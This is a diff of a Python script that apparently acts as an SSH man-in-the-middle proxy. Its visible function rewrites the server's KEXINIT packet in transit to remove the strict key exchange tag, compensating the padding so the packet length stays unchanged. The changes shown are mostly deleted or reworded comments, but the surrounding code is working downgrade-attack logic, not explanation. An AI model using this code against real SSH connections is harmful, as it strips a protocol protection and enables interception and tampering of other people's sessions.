@@ -66,14 +66,6 @@ def pipe_socket_stream(in_socket, out_socket):
     out_socket.close()
 
 def strip_strict_kex_from_kexinit(data):
-    # SSH_MSG_KEXINIT structure (unencrypted):
-    # 0-3:   packet_length (uint32 big-endian)
-    # 4:     padding_length (byte)
-    # 5:     message type (20 = KEXINIT)
-    # 6-21:  cookie (16 random bytes)
-    # 22-25: kex_algorithms length (uint32 big-endian)
-    # 26...: kex_algorithms string (comma-separated)
-    # end:   padding (padding_length bytes)
     packet_len = struct.unpack('>I', data[0:4])[0]
     padding_len = data[4]
     kex_alg_len = struct.unpack('>I', data[22:26])[0]
@@ -83,7 +75,7 @@ def strip_strict_kex_from_kexinit(data):
         print("[!] kex-strict-s-v00@openssh.com not found in server KEXINIT, server may not support strict kex.", flush=True)
         return data
 
-    # Remove the tag, handling comma on either side
+    # Remove the tag, handles comma on either side
     if b',' + STRICT_KEX_SERVER_TAG in kex_alg:
         new_kex_alg = kex_alg.replace(b',' + STRICT_KEX_SERVER_TAG, b'')
     else:
@@ -91,19 +83,17 @@ def strip_strict_kex_from_kexinit(data):
 
     len_diff = len(kex_alg) - len(new_kex_alg)
 
-    # Update kex_algorithms length field (bytes 22-25)
+    # Update kex_algorithms length field 
     new_kex_alg_len_bytes = struct.pack('>I', kex_alg_len - len_diff)
 
     # Keep packet_length the same by increasing padding to compensate.
-    # This preserves block alignment (SSH requires packet size % 8 == 0).
     new_padding_len = padding_len + len_diff
     new_padding_len_byte = bytes([new_padding_len])
     new_padding = b'\x00' * new_padding_len
 
-    # Reconstruct: packet_length (unchanged) + new padding_length + cookie + new kex_alg_len + new kex_alg + rest of payload (excluding old padding) + new padding
     # Append any trailing data after the KEXINIT packet (recv may return more than one packet)
     payload_end = 4 + packet_len - padding_len  # end of real payload, start of old padding
-    kexinit_total = 4 + packet_len              # total bytes consumed by KEXINIT packet
+    kexinit_total = 4 + packet_len              # total bytes of KEXINIT packet
     trailing = data[kexinit_total:]             # any extra packets received in the same recv call
     new_data = data[0:4] + new_padding_len_byte + data[5:22] + new_kex_alg_len_bytes + new_kex_alg + data[26 + kex_alg_len:payload_end] + new_padding + trailing
 
